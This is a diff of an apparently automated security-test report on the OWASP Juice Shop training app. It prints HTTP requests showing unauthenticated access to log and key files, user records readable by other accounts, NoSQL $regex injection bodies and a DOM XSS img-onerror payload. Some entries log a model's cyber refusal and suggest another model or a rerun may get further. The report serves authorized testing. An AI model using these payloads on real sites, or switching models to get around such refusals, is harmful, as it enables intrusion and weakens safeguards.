-Test agent's account: An unauthenticated request downloaded a server access log file, the same 5189-byte answer a signed-in account received. A random path next to it returned 404.
-```
-
-**Normal request · step 6** · `GET /support/logs/access.log.2026-12-06` as account-1 → 200, 5189 bytes
-
-```text
-Test agent: Signed-in account downloads the log file (200, 5189 bytes)
-```
-
-```http
-GET /support/logs/access.log.2026-12-06 HTTP/1.1
-
-HTTP/1.1 200 OK
-
-[body not kept: compared in code only (VER-057)]
-```
-
-**Attack · step 7** · `GET /support/logs/access.log.2026-12-06` as anonymous → 200, 5189 bytes
-
-```text
-Test agent: Same file requested without credentials: 200, 5189 bytes
-```
-
-```http
-GET /support/logs/access.log.2026-12-06 HTTP/1.1
-
-HTTP/1.1 200 OK
-
-[binary body]
-```
-
-**Control · step 8** · `GET /support/logs/vrf35833f3fd1a05dfc` as anonymous → 404, 1054 bytes
-
-```text
-Test agent: Random neighbouring path returns 404
-```
-
-```http
-GET /support/logs/vrf35833f3fd1a05dfc HTTP/1.1
-
-HTTP/1.1 404 Not Found
-
-[body not kept: compared in code only (VER-057)]
-```
-
-Cross-run key `server.ts|CWE-200` · files: `evidence/T-042-exchanges.json`, `evidence/T-042-poc.har` · [test details](#details-t-042)
-
-<a id="t-045"></a>
-#### 🟥 T-045 · Whole key, log and quarantine directories served — routes/keyServer.ts:14
-
-| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
-| --- | --- | --- | --- | --- | --- |
-| 🟥 **Verified**, medium confidence | 🟠 High, unchanged | CWE-552 · access control | clear | 2026-12-06 13:40 UTC | [F-045](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-045) |
-
-**What the test showed:** Files accessible to outsiders, because without a login, GET /encryptionkeys/premium.key returns the same answer as for account-1.
-
-- ✓ **Access shown:** without login got the answer of step 10, identical as compared in code (step 11).
-- ✓ **Control:** random path next to it, without login: 404 (step 12), so the target does not answer every path alike.
-- ✓ **Rule:** The request requires a signed-in account. Source: assumed by the Verifier for finding T-045; no rule was declared for the request.
-
-Confirmed: the access violates the rule.
-
-- **Limits:** The access comparison and its expected restriction are recorded separately.
-- **Application screenshot:** none, the proof browser is unavailable.
-
-**Requests** (bold: the steps the proof rests on)
-
-| Step | Request | Identity | Answer |
-| --- | --- | --- | --- |
-| **3** | `GET /encryptionkeys/jwt.pub` | account-1 | 200, 248 bytes |
-| **4** | `GET /encryptionkeys/jwt.pub` | anonymous | 200, 248 bytes |
-| **5** | `GET /encryptionkeys/vrfe6bb24decc2ed01c` | anonymous | 404, 1074 bytes |
-| **10** | `GET /encryptionkeys/premium.key` | account-1 | 200, 50 bytes |
-| **11** | `GET /encryptionkeys/premium.key` | anonymous | 200, 50 bytes |
-| **12** | `GET /encryptionkeys/vrfe6bb24de6d2a834c` | anonymous | 404, 1074 bytes |
-
-##### Proof of concept
-
-⟦…⟧ marks what the proof rests on. All requests and responses: `evidence/T-045-poc.har`.
-
-The test agent chose the steps, excerpts and marks below; the Verifier found each in the record. It left out the excerpt of step 10, whose answer is withheld or not kept; the excerpt of step 11, whose answer is withheld or not kept; the excerpt of step 12, whose answer is withheld or not kept; the excerpt of step 3, whose answer is withheld or not kept; the excerpt of step 4, whose answer is withheld or not kept; the excerpt of step 5, whose answer is withheld or not kept; mark 2, which is not in the answer shown of step 11.
-
-```text
-Test agent's account: The attacker sent an unauthenticated GET for /encryptionkeys/premium.key and got the same 200 response of 50 bytes as a signed-in account. The log and quarantine directories were not tested, and the file contents were not kept.
-```
-
-**Normal request · step 10** · `GET /encryptionkeys/premium.key` as account-1 → 200, 50 bytes
-
-```text
-Test agent: Signed-in account-1 requests premium.key
-```
-
-```http
-GET /encryptionkeys/premium.key HTTP/1.1
-
-HTTP/1.1 200 OK
-
-[body not kept: compared in code only (VER-057)]
-```
-
-**Attack · step 11** · `GET /encryptionkeys/premium.key` as anonymous → 200, 50 bytes
-
-```text
-Test agent: Anonymous request for premium.key without credentials succeeds
-⟦GET /encryptionkeys/premium.key HTTP/1.1⟧: Anonymous request with no authorization header
-```
-
-```http
-⟦GET /encryptionkeys/premium.key HTTP/1.1⟧
-
-HTTP/1.1 200 OK
-
-[binary body]
-```
-
-**Control · step 12** · `GET /encryptionkeys/vrfe6bb24de6d2a834c` as anonymous → 404, 1074 bytes
-
-```text
-Test agent: Control: a nonexistent name in the same directory returns 404
-⟦HTTP/1.1 404 Not Found⟧: Only existing files are served
-```
-
-```http
-GET /encryptionkeys/vrfe6bb24de6d2a834c HTTP/1.1
-
-⟦HTTP/1.1 404 Not Found⟧
-
-[body not kept: compared in code only (VER-057)]
-```
-
-**Control · step 3** · `GET /encryptionkeys/jwt.pub` as account-1 → 200, 248 bytes
-
-```text
-Test agent: Control: jwt.pub (a public key) is also served to account-1, so it is not itself a finding
-```
-
-```http
-GET /encryptionkeys/jwt.pub HTTP/1.1
-
-HTTP/1.1 200 OK
-
-[body not kept: compared in code only (VER-057)]
-```
-
-**Control · step 4** · `GET /encryptionkeys/jwt.pub` as anonymous → 200, 248 bytes
-
-```text
-Test agent: Control: jwt.pub is served anonymously too
-```
-
-```http
-GET /encryptionkeys/jwt.pub HTTP/1.1
-
-HTTP/1.1 200 OK
-
-[binary body]
-```
-
-**Control · step 5** · `GET /encryptionkeys/vrfe6bb24decc2ed01c` as anonymous → 404, 1074 bytes
-
-```text
-Test agent: Control: a random name returns 404
-```
-
-```http
-GET /encryptionkeys/vrfe6bb24decc2ed01c HTTP/1.1
-
-HTTP/1.1 404 Not Found
-
-[body not kept: compared in code only (VER-057)]
-```
-
-Cross-run key `routes/keyserver.ts|CWE-552` · files: `evidence/T-045-exchanges.json`, `evidence/T-045-poc.har` · [test details](#details-t-045)
-
-<a id="t-050"></a>
-#### 🟥 T-050 · User list exposed to any authenticated caller — server.ts:638
-
-| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
-| --- | --- | --- | --- | --- | --- |
-| 🟥 **Verified**, medium confidence | 🟠 High, unchanged | CWE-862 · access control | clear | 2026-12-06 13:41 UTC | [F-050](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-050) |
-
-**What the test showed:** Missing authorization, because account-1 gets the same answer from GET /rest/user/authentication-details as the privileged account admin-1.
-
-- ✓ **Access shown:** account-1 got the answer of step 2, identical as compared in code (step 4).
-- ✓ **Control:** without login: 401 (step 3), so the resource is not open to everyone.
-- ✓ **Rule:** Only a privileged account may use the function. Source: assumed by the Verifier for finding T-050; no rule was declared for the request.
-
-Confirmed: the access violates the rule.
-
-- **Limits:** The access comparison and its expected restriction are recorded separately.
-- **Application screenshot:** none, the proof browser is unavailable.
-
-**Requests** (bold: the steps the proof rests on)
-
-| Step | Request | Identity | Answer |
-| --- | --- | --- | --- |
-| **2** | `GET /rest/user/authentication-details` | admin-1 | 200, 8953 bytes |
-| **3** | `GET /rest/user/authentication-details` | anonymous | 401, 972 bytes |
-| **4** | `GET /rest/user/authentication-details` | account-1 | 200, 8953 bytes |
-
-##### Proof of concept
-
-⟦…⟧ marks what the proof rests on. All requests and responses: `evidence/T-050-8620f6e64f56aa1c-poc.har`.
-
-The test agent chose the steps, excerpts and marks below; the Verifier found each in the record. It left out the second entry of step 4; mark 2, which is not in the answer shown of step 4.
-
-```text
-Test agent's account: The attacker, signed in as an ordinary account, requested the user list and got the same 200 response with all user records that the admin got. The request without credentials was refused with 401.
-```
-
-**Normal request · step 2** · `GET /rest/user/authentication-details` as admin-1 → 200, 8953 bytes
-
-```text
-Test agent: Admin requests the user list and receives all records
-```
-
-```http
-GET /rest/user/authentication-details HTTP/1.1
-
-HTTP/1.1 200 OK
-content-type: application/json; charset=utf-8
-
-HTTP/1.1 200 OK
-```
-
-**Control · step 3** · `GET /rest/user/authentication-details` as anonymous → 401, 972 bytes
-
-```text
-Test agent: Request without credentials is rejected
-⟦HTTP/1.1 401 Unauthorized⟧: Only authentication is required, not a privileged role
-```
-
-```http
-GET /rest/user/authentication-details HTTP/1.1
-
-⟦HTTP/1.1 401 Unauthorized⟧
-content-type: text/html; charset=utf-8
-
-⟦HTTP/1.1 401 Unauthorized⟧
-```
-
-**Attack · step 4** · `GET /rest/user/authentication-details` as account-1 → 200, 8953 bytes
-
-```text
-Test agent: Normal account-1 requests the same list
-⟦HTTP/1.1 200 OK⟧: Normal account is allowed to read the list
-```
-
-```http
-GET /rest/user/authentication-details HTTP/1.1
-
-⟦HTTP/1.1 200 OK⟧
-content-type: application/json; charset=utf-8
-
-⟦HTTP/1.1 200 OK⟧
-```
-
-Cross-run key `server.ts|CWE-862` · files: `evidence/T-050-8620f6e64f56aa1c-exchanges.json`, `evidence/T-050-8620f6e64f56aa1c-poc.har` · [test details](#details-t-050)
-
-<a id="t-001"></a>
-#### 🟨 T-001 · Systemic IDOR Trusted Owner ID
-
-| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
-| --- | --- | --- | --- | --- | --- |
-| 🟨 **Undecided**, low confidence | 🔴 Critical, unchanged | CWE-639 · access control | clear | 2026-12-06 13:35 UTC | [F-001](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-001) |
-
-**Why not confirmed:** Model refused to answer: Claude CLI call failed: model_refused (cyber, exit 1). Another model (--model) or a new run may get further.
-
-**Requests**
-
-| Step | Request | Identity | Answer |
-| --- | --- | --- | --- |
-| 3 | `POST /rest/memories` | account-1 | 400, 30 bytes |
-
-Cross-run key `routes/memory.ts|CWE-639` · files: `evidence/T-001-poc.har` · [test details](#details-t-001)
-
-<a id="t-004"></a>
-#### 🟨 T-004 · Basket ownership checks missing across basket, coupon and order routes
-
-| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
-| --- | --- | --- | --- | --- | --- |
-| 🟨 **Undecided**, low confidence | 🟠 High, unchanged | CWE-639 · access control | needs-attention | 2026-12-06 13:38 UTC | [F-004](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-004) |
-
-**Why not confirmed:** No proof: the agent's confirmation failed the proof check: cite account-1's answered read of its own record, one whose complete answer names its user name and no other account's, or one whose identifier account-1's GET of /rest/basket lists while the other account's GET of it does not hold it; cite both.
+**Why not confirmed:** No proof: the test ran, but the controls stopped at step 15, where control 'baseline #1' got no answer.
 
 **Requests** (bold: the steps the verdict rests on)
 
 | Step | Request | Identity | Answer |
 | --- | --- | --- | --- |
-| **3** | `GET /rest/basket/1` | account-1 | 200, 1994 bytes |
-| **4** | `GET /rest/basket/1` | account-2 | 200, 1994 bytes |
-| **5** | `GET /rest/basket/1` | anonymous | 401, 972 bytes |
-| **6** | `GET /rest/basket/2` | account-2 | 200, 793 bytes |
-| 8 | `GET /rest/basket/1` | account-1 | 200, 1994 bytes |
-| 9 | `GET /rest/basket` | account-1 | 500, 2425 bytes |
+| 4 | `GET /rest/products/1/reviews` | account-1 | 200, 369 bytes |
+| **7** | `POST /rest/products/reviews` | account-1 | 400, 24 bytes |
+| **8** | `POST /rest/products/reviews` | account-1 | 404, 21 bytes |
+| **9** | `POST /rest/products/reviews` | account-1 | 400, 24 bytes |
+| **10** | `POST /rest/products/reviews` | account-1 | 404, 21 bytes |
 
 ##### Proof of concept
 
-⟦…⟧ marks what the proof rests on. All requests and responses: `evidence/T-004-poc.har`.
+⟦…⟧ marks what the proof rests on. All requests and responses: `evidence/T-091-poc.har`.
 
 ```text
 Excerpts composed by the Verifier: the test agent composed no presentation.
 ```
 
-**Normal request · step 3** (owner reads its record) · `GET /rest/basket/1` as account-1 → 200, 1994 bytes
-
-```http
-GET /rest/basket/1 HTTP/1.1
-authorization: ⟦[identity account-1]⟧
-
-HTTP/1.1 200 OK
-content-type: application/json; charset=utf-8
-
-Selected JSON fields (other content in HAR):
-/data/id: 1
-/data/UserId: 1
-/data/Products/0/id: 1
-/data/Products/0/BasketItem/id: 1
-/data/Products/1/id: 2
-/data/Products/1/BasketItem/id: 2
-/data/Products/2/id: 3
-```
-
-**Normal request · step 6** (another account reads its own record) · `GET /rest/basket/2` as account-2 → 200, 793 bytes
-
-```http
-GET /rest/basket/2 HTTP/1.1
-authorization: ⟦[identity account-2]⟧
-
-HTTP/1.1 200 OK
-content-type: application/json; charset=utf-8
-
-Selected JSON fields (other content in HAR):
-/data/id: 2
-/data/UserId: 2
-/data/Products/0/id: 4
-/data/Products/0/BasketItem/id: 4
-/status: "success"
-/data/coupon: null
-/data/createdAt: "2026-12-06T12:50:04.283Z"
-```
-
-**Attack · step 4** (another account reads the owner's record) · `GET /rest/basket/1` as account-2 → 200, 1994 bytes
+**Step 7** · `POST /rest/products/reviews` as account-1 → 400, 24 bytes
 
 ```text
-Compared with the normal request in step 3: same status 200, the identical answer, compared in code over the whole body.
+engine error: no
 ```
 
 ```http
-GET /rest/basket/1 HTTP/1.1
-authorization: ⟦[identity account-2]⟧
-
-HTTP/1.1 200 OK
-content-type: application/json; charset=utf-8
-
-Selected JSON fields (other content in HAR):
-/data/id: 1
-/data/UserId: 1
-/data/Products/0/id: 1
-/data/Products/0/BasketItem/id: 1
-/data/Products/1/id: 2
-/data/Products/1/BasketItem/id: 2
-/data/Products/2/id: 3
-```
-
-**Control · step 5** (without login) · `GET /rest/basket/1` as anonymous → 401, 972 bytes
-
-```http
-GET /rest/basket/1 HTTP/1.1
-
-HTTP/1.1 401 Unauthorized
-content-type: text/html; charset=utf-8
-
-Visible text: UnauthorizedError: No Authorization header was found OWASP Juice Shop (Express ^4.22.1) 401 UnauthorizedError: No Authorization header was found
-```
-
-Cross-run key `routes/basket.ts|CWE-639` · files: `evidence/T-004-poc.har` · [test details](#details-t-004)
-
-<a id="t-058"></a>
-#### 🟨 T-058 · Basket item routes lack ownership check — server.ts:389
-
-| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
-| --- | --- | --- | --- | --- | --- |
-| 🟨 **Undecided**, low confidence | 🟠 High, unchanged | CWE-639 · access control | clear | 2026-12-06 13:43 UTC | [F-058](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-058) |
-
-**Why not confirmed:** No proof: only account-1 sent requests; the comparison with another account is missing.
-
-- **Deviation:** the owner created its own test resource with POST /api/BasketItems, a route the assessment names for this resource outside this finding (VER-043).
-
-**Requests** (bold: the steps the verdict rests on)
-
-| Step | Request | Identity | Answer |
-| --- | --- | --- | --- |
-| **2** | `POST /api/BasketItems` | account-1 | 401, 30 bytes |
-| **3** | `GET /rest/user/whoami` | account-1 | 200, 11 bytes |
-| 7 | `GET /rest/basket/1` | account-1 | 200, 1994 bytes |
-| **10** | `POST /api/BasketItems` | account-1 | 401, 30 bytes |
-| **11** | `GET /rest/user/whoami?fields=id%2Cemail` | account-1 | 200, 11 bytes |
-
-##### Proof of concept
-
-⟦…⟧ marks what the proof rests on. All requests and responses: `evidence/T-058-poc.har`.
-
-```text
-Excerpts composed by the Verifier: the test agent composed no presentation.
-```
-
-**Normal request · step 2** (owner creates the record) · `POST /api/BasketItems` as account-1 → 401, 30 bytes
-
-```http
-POST /api/BasketItems HTTP/1.1
-authorization: ⟦[identity account-1]⟧
+POST /rest/products/reviews HTTP/1.1
+authorization: [identity account-1]
 content-type: application/json
 
-{"ProductId":1,"BasketId":1,"quantity":1,"note":"vrf206cb6a5911bad37"}
-
-HTTP/1.1 401 Unauthorized
-content-type: text/html; charset=utf-8
-
-{'error' : 'Invalid BasketId'}
-```
-
-**Normal request · step 3** (owner reads its record) · `GET /rest/user/whoami` as account-1 → 200, 11 bytes
-
-```http
-GET /rest/user/whoami HTTP/1.1
-authorization: ⟦[identity account-1]⟧
-
-HTTP/1.1 200 OK
-content-type: application/json; charset=utf-8
-
-{"user":{}}
-```
-
-**Normal request · step 10** (owner creates the record) · `POST /api/BasketItems` as account-1 → 401, 30 bytes
-
-```http
-POST /api/BasketItems HTTP/1.1
-authorization: ⟦[identity account-1]⟧
-content-type: application/json
-
-{"ProductId":1,"BasketId":1,"quantity":1,"marker":"vrf206cb6a5"}
-
-HTTP/1.1 401 Unauthorized
-content-type: text/html; charset=utf-8
-
-{'error' : 'Invalid BasketId'}
-```
-
-**Normal request · step 11** (owner reads its record) · `GET /rest/user/whoami?fields=id%2Cemail` as account-1 → 200, 11 bytes
-
-```http
-GET /rest/user/whoami?fields=id%2Cemail HTTP/1.1
-authorization: ⟦[identity account-1]⟧
-
-HTTP/1.1 200 OK
-content-type: application/json; charset=utf-8
-
-{"user":{}}
-```
-
-Cross-run key `server.ts|CWE-639` · files: `evidence/T-058-poc.har` · [test details](#details-t-058)
-
-<a id="t-059"></a>
-#### 🟨 T-059 · Users API exposes every account to any authenticated user — server.ts:395
-
-| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
-| --- | --- | --- | --- | --- | --- |
-| 🟨 **Undecided**, low confidence | 🟠 High, unchanged | CWE-639 · access control | needs-attention | 2026-12-06 13:45 UTC | [F-059](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-059) |
-
-**Why not confirmed:** No proof: the agent's confirmation failed the proof check: cite a read of the owner's record without a role.
-
-**Requests** (bold: the steps the verdict rests on)
-
-| Step | Request | Identity | Answer |
-| --- | --- | --- | --- |
-| **2** | `GET /api/Users` | account-1 | 200, 6911 bytes |
-| **3** | `GET /api/Users` | account-2 | 200, 6911 bytes |
-| 4 | `GET /rest/user/whoami` | account-1 | 200, 11 bytes |
-| 8 | `GET /rest/user/whoami?fields=id%2Cemail` | account-1 | 200, 11 bytes |
-| **11** | `GET /api/Users/2` | account-1 | 200, 297 bytes |
-
-##### Proof of concept
-
-⟦…⟧ marks what the proof rests on. All requests and responses: `evidence/T-059-83dfdc906a748d28-poc.har`.
-
-The test agent chose the steps, excerpts and marks below; the Verifier found each in the record. It left out the excerpt of step 2, which is not an exact quote from its recorded answer; the excerpt of step 3, which is not an exact quote from its recorded answer; the excerpt of step 11, which is not an exact quote from its recorded answer; mark 1, which is not in the answer shown of step 11.
-
-```text
-Test agent's account: Any authenticated customer can read another account's full user record via GET /api/Users/:id with no ownership check, and GET /api/Users returns every account's data to any logged-in user.
-```
-
-**Normal request · step 2** · `GET /api/Users` as account-1 → 200, 6911 bytes
-
-```text
-Test agent: account-1 lists all users via GET /api/Users
-```
-
-```http
-GET /api/Users HTTP/1.1
-
-HTTP/1.1 200 OK
-content-type: application/json; charset=utf-8
-```
-
-**Control · step 3** · `GET /api/Users` as account-2 → 200, 6911 bytes
-
-```text
-Test agent: account-2 gets the byte-identical full user list
-```
-
-```http
-GET /api/Users HTTP/1.1
-
-HTTP/1.1 200 OK
-content-type: application/json; charset=utf-8
-```
-
-**Attack · step 11** · `GET /api/Users/2` as account-1 → 200, 297 bytes
-
-```text
-Test agent: account-1 directly reads another account's record by id
-```
-
-```http
-GET /api/Users/2 HTTP/1.1
-
-HTTP/1.1 200 OK
-content-type: application/json; charset=utf-8
-```
-
-Cross-run key `server.ts|CWE-639` · files: `evidence/T-059-83dfdc906a748d28-poc.har` · [test details](#details-t-059)
-
-<a id="t-063"></a>
-#### 🟨 T-063 · Key and log files served without authorization — server.ts:301
-
-| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
-| --- | --- | --- | --- | --- | --- |
-| 🟨 **Undecided**, low confidence | 🟠 High, unchanged | CWE-862 · access control | needs-attention | 2026-12-06 13:45 UTC | [F-063](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-063) |
-
-**Why not confirmed:** Model refused to answer: Claude CLI call failed: model_refused (cyber, exit 1). Another model (--model) or a new run may get further.
-
-Cross-run key `server.ts|CWE-862` · [test details](#details-t-063)
-
-<a id="t-005"></a>
-#### 🟨 T-005 · Missing ownership checks on object routes
-
-| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
-| --- | --- | --- | --- | --- | --- |
-| 🟨 **Undecided** | 🟠 High, unchanged | CWE-639 · access control | not-reviewed | 2026-12-06 13:47 UTC | [F-005](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-005) |
-
-**Why not confirmed:** Agent stuck: it kept repeating a step it had already taken. A new run may get further.
-
-- **Deviation:** the owner created its own test resource with POST /api/Addresss, a route the assessment names for this resource outside this finding (VER-043).
-
-**Requests**
-
-| Step | Request | Identity | Answer |
-| --- | --- | --- | --- |
-| 2 | `POST /api/Addresss` | account-1 | 201, 287 bytes |
-| 3 | `GET /api/Addresss/7` | account-1 | 200, 287 bytes |
-| 4 | `PUT /api/Addresss/7` | account-2 | 200, 287 bytes |
-| 5 | `GET /api/Addresss/7` | account-1 | 400, 56 bytes |
-| 6 | `GET /api/Addresss/7` | account-2 | 200, 287 bytes |
-
-Cross-run key `server.ts|CWE-639` · files: `evidence/T-005-poc.har` · [test details](#details-t-005)
-
-<a id="t-028"></a>
-#### 🟨 T-028 · Basket item update lacks ownership check — routes/basketItems.ts:68
-
-| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
-| --- | --- | --- | --- | --- | --- |
-| 🟨 **Undecided**, low confidence | 🟠 High, unchanged | CWE-639 · access control | clear | 2026-12-06 13:51 UTC | [F-028](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-028) |
-
-**Why not confirmed:** No proof: only account-1 sent requests; the comparison with another account is missing.
-
-- **Deviation:** the owner created its own test resource with POST /api/BasketItems, a route the assessment names for this resource outside this finding (VER-043).
-
-**Requests** (bold: the steps the verdict rests on)
-
-| Step | Request | Identity | Answer |
-| --- | --- | --- | --- |
-| 5 | `GET /rest/user/whoami` | account-1 | 200, 11 bytes |
-| **6** | `GET /rest/basket/1` | account-1 | 200, 1994 bytes |
-| **8** | `POST /api/BasketItems` | account-1 | 400, 61 bytes |
-| **11** | `POST /api/BasketItems` | account-1 | 401, 30 bytes |
-
-##### Proof of concept
-
-⟦…⟧ marks what the proof rests on. All requests and responses: `evidence/T-028-poc.har`.
-
-```text
-Excerpts composed by the Verifier: the test agent composed no presentation.
-```
-
-**Normal request · step 6** (owner reads its record) · `GET /rest/basket/1` as account-1 → 200, 1994 bytes
-
-```http
-GET /rest/basket/1 HTTP/1.1
-authorization: ⟦[identity account-1]⟧
-
-HTTP/1.1 200 OK
-content-type: application/json; charset=utf-8
-
-Selected JSON fields (other content in HAR):
-/data/id: 1
-/data/UserId: 1
-/data/Products/0/id: 1
-/data/Products/0/BasketItem/id: 1
-/data/Products/1/id: 2
-/data/Products/1/BasketItem/id: 2
-/data/Products/2/id: 3
-```
-
-**Normal request · step 8** (owner creates the record) · `POST /api/BasketItems` as account-1 → 400, 61 bytes
-
-```http
-POST /api/BasketItems HTTP/1.1
-authorization: ⟦[identity account-1]⟧
-content-type: application/json
-
-{"BasketId":1,"ProductId":1,"quantity":"vrf5e4ef111b75cc388"}
+{"id":{"$regex":"⟦(vrfbe462ec1843ed2f6⟧"}}
 
 HTTP/1.1 400 Bad Request
 content-type: application/json; charset=utf-8
 
-{"error":"You can order only up to 5 items of this product."}
+{"error":"Wrong Params"}
 ```
 
-**Normal request · step 11** (owner creates the record) · `POST /api/BasketItems` as account-1 → 401, 30 bytes
+**Step 8** · `POST /rest/products/reviews` as account-1 → 404, 21 bytes
+
+```text
+engine error: no
+```
 
 ```http
-POST /api/BasketItems HTTP/1.1
-authorization: ⟦[identity account-1]⟧
+POST /rest/products/reviews HTTP/1.1
+authorization: [identity account-1]
 content-type: application/json
 
-{"BasketId":1,"ProductId":1,"quantity":1,"marker":"vrf5e4ef111"}
+{"id":{"$regex":"⟦vrfbe462ec1843ed2f6⟧"}}
 
-HTTP/1.1 401 Unauthorized
-content-type: text/html; charset=utf-8
+HTTP/1.1 404 Not Found
+content-type: application/json; charset=utf-8
 
-{'error' : 'Invalid BasketId'}
+{"error":"Not found"}
 ```
 
-Cross-run key `routes/basketitems.ts|CWE-639` · files: `evidence/T-028-poc.har` · [test details](#details-t-028)
+**Step 9** · `POST /rest/products/reviews` as account-1 → 400, 24 bytes
 
-<a id="t-055"></a>
-#### 🟨 T-055 · Basket item add accepts foreign basket id — routes/basketItems.ts:37
+```text
+engine error: no
+```
+
+```http
+POST /rest/products/reviews HTTP/1.1
+authorization: [identity account-1]
+content-type: application/json
+
+{"id":{"$regex":"⟦(vrfbe462ec1843ed2f6⟧"}}
+
+HTTP/1.1 400 Bad Request
+content-type: application/json; charset=utf-8
+
+{"error":"Wrong Params"}
+```
+
+**Step 10** · `POST /rest/products/reviews` as account-1 → 404, 21 bytes
+
+```text
+engine error: no
+```
+
+```http
+POST /rest/products/reviews HTTP/1.1
+authorization: [identity account-1]
+content-type: application/json
+
+{"id":{"$regex":"⟦vrfbe462ec1843ed2f6⟧"}}
+
+HTTP/1.1 404 Not Found
+content-type: application/json; charset=utf-8
+
+{"error":"Not found"}
+```
+
+Cross-run key `routes/likeproductreviews.ts|CWE-943` · files: `evidence/T-091-poc.har`, `evidence/T-091-nosql-operator-injection-in-review-like-http-1.png` · [test details](#details-t-091)
+
+### Cross-Site Scripting (XSS)
+
+<a id="t-038"></a>
+#### 🟥 T-038 · DOM XSS — search-result.component.html:11
 
 | Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
 | --- | --- | --- | --- | --- | --- |
-| 🟨 **Undecided** | 🟠 High, unchanged | CWE-639 · access control | not-reviewed | 2026-12-06 13:53 UTC | [F-055](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-055) |
+| 🟥 **Verified**, high confidence | 🟠 High, unchanged | CWE-79 · XSS | not-reviewed | 2026-12-06 16:08 UTC | [F-038](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-038) |
+
+**What the test showed:** Cross-site scripting, because a script sent in the request ran in the browser.
+
+- ✓ **Why this proves it:** The browser showed a dialog with the Verifier's random marker. Only a script that ran can produce it; a payload that is merely reflected in the answer does not count.
+
+The Verifier checked this in code against the recorded steps; a model's verdict alone never confirms.
+
+**Requests** (bold: the steps the proof rests on)
+
+| Step | Request | Identity | Answer |
+| --- | --- | --- | --- |
+| **1** | `browser GET /#/search?q=<img src=x onerror="alert('vrf2a5c6c65'.concat('dce785e3'))">` | anonymous | 200, 9984 bytes, marker executed, 42 requests |
+
+##### Exploit in the application
+
+![Application screenshot evidence/T-038-1c48c1664c7cef78-dom-xss.png](evidence/T-038-1c48c1664c7cef78-dom-xss.png)
+
+```text
+Application browser capture; highlights and captions added by the Verifier. Illustrates recorded step 1. View as anonymous. Dialog drawn from the recorded execution event.
+```
+
+```text
+Test agent's explanation: Screenshot shows the search page after the injected onerror payload fired an alert dialog with the marker value.
+```
+
+
+##### Evidence images
+
+![Evidence image evidence/T-038-1c48c1664c7cef78-dom-xss-http-2.png](evidence/T-038-1c48c1664c7cef78-dom-xss-http-2.png)
+
+![Evidence image evidence/T-038-1c48c1664c7cef78-dom-xss-explanation-1.png](evidence/T-038-1c48c1664c7cef78-dom-xss-explanation-1.png)
+
+
+##### Proof of concept
+
+⟦…⟧ marks what the proof rests on. All requests and responses: `evidence/T-038-1c48c1664c7cef78-poc.har`.
+
+The test agent chose the steps, excerpts and marks below; the Verifier found each in the record.
+
+```text
+Test agent's account: The attacker supplies a link whose fragment carries an img onerror payload in q; the browser loaded the app and the payload ran as script. The recorded HTTP answer shows only the app shell.
+```
+
+**Attack · step 1** · `GET /#/search?q=<img src=x onerror="alert('vrf2a5c6c65'.concat('dce785e3'))">` as anonymous → 200, 9984 bytes, marker executed, 42 requests
+
+```text
+Test agent: Anonymous browser opens search route with payload in fragment; app shell loads
+Verifier's observation: marker executed
+⟦HTTP/1.1 200 OK⟧: App shell loaded; payload then handled in the browser
+```
+
+```http
+GET / HTTP/1.1
+
+⟦HTTP/1.1 200 OK⟧
+content-type: text/html; charset=UTF-8
+
+⟦HTTP/1.1 200 OK⟧
+```
+
+Cross-run key `frontend/src/app/search-result/search-result.component.html|CWE-79` · files: `evidence/T-038-1c48c1664c7cef78-dom-xss.json`, `evidence/T-038-1c48c1664c7cef78-dom-xss.png`, `evidence/T-038-1c48c1664c7cef78-poc.har`, `evidence/T-038-1c48c1664c7cef78-dom-xss-http-2.png`, `evidence/T-038-1c48c1664c7cef78-dom-xss-explanation-1.png` · [test details](#details-t-038)
+
+<a id="t-040"></a>
+#### 🟥 T-040 · Search query parameter rendered as trusted HTML — search-result.component.ts:146
+
+| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
+| --- | --- | --- | --- | --- | --- |
+| 🟥 **Verified**, high confidence | 🟠 High, unchanged | CWE-79 · XSS | not-reviewed | 2026-12-06 16:09 UTC | [F-040](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-040) |
+
+**What the test showed:** Cross-site scripting, because a script sent in the request ran in the browser.
+
+- ✓ **Why this proves it:** The browser showed a dialog with the Verifier's random marker. Only a script that ran can produce it; a payload that is merely reflected in the answer does not count.
+
+The Verifier checked this in code against the recorded steps; a model's verdict alone never confirms.
+
+**Requests** (bold: the steps the proof rests on)
+
+| Step | Request | Identity | Answer |
+| --- | --- | --- | --- |
+| **1** | `browser GET /#/search?q=%3Cimg%20src%3Dx%20onerror%3D%22alert(%27vrf007e8ddc%27.concat(%2…` | anonymous | 200, 9984 bytes, marker executed, 42 requests |
+
+##### Exploit in the application
+
+![Application screenshot evidence/T-040-bc1c1d1380921e85-search-query-parameter-rendered-as-trusted-html.png](evidence/T-040-bc1c1d1380921e85-search-query-parameter-rendered-as-trusted-html.png)
+
+```text
+Application browser capture; highlights and captions added by the Verifier. Illustrates recorded step 1. View as anonymous. Dialog drawn from the recorded execution event.
+```
+
+```text
+Test agent's explanation: Screenshot shows the search page after navigation, with the injected img tag triggering a JavaScript alert dialog containing the proof marker.
+```
+
+
+##### Evidence images
+
+![Evidence image evidence/T-040-bc1c1d1380921e85-search-query-parameter-rendered-as-trusted-html-http-1.png](evidence/T-040-bc1c1d1380921e85-search-query-parameter-rendered-as-trusted-html-http-1.png)
+
+
